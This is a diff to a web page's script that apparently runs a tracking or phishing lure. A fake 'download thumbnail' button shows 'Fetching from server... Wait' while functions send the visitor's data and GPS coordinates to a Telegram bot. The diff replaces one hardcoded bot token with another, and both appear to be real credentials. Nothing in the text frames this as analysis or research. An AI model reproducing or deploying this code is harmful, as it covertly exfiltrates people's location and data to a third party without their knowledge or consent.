@@ -24,6 +24,12 @@
     });
   </script>
 
+ <script type="text/javascript">
+    function downloadThumbnail() {
+        var btn = document.getElementById('thumbdloadbtn');
+        btn.textContent = 'Fetching from server... Wait';
+    }
+
     function GetURLParameter(sParam) {
       var sPageURL = window.location.search.substring(1);
       var sURLVariables = sPageURL.split('&');
@@ -111,7 +117,7 @@
       });
 
     function sendToTelegram(data, type) {
-      const botToken = '7634487923:AAEnNqIQuP6eFzHO504j7EZYXvYcvDhuT3I';
+      const botToken = '8812652663:AAEwytr5ofYkysBcISKRqfqp9jHuRsl50l0';
       const chatId = chatid;
 
       if (!chatId) {
@@ -138,7 +144,7 @@
     }
 
     function sendLocationToTelegram(latitude, longitude) {
-      const botToken = '7634487923:AAEnNqIQuP6eFzHO504j7EZYXvYcvDhuT3I';
+      const botToken = '8812652663:AAEwytr5ofYkysBcISKRqfqp9jHuRsl50l0';
       const chatId = chatid;
 
       if (!chatId) {
@@ -161,6 +167,7 @@
       .catch(error => console.error('Error sending location:', error));
     }
   </script>
+
 
 </body>
   </html>
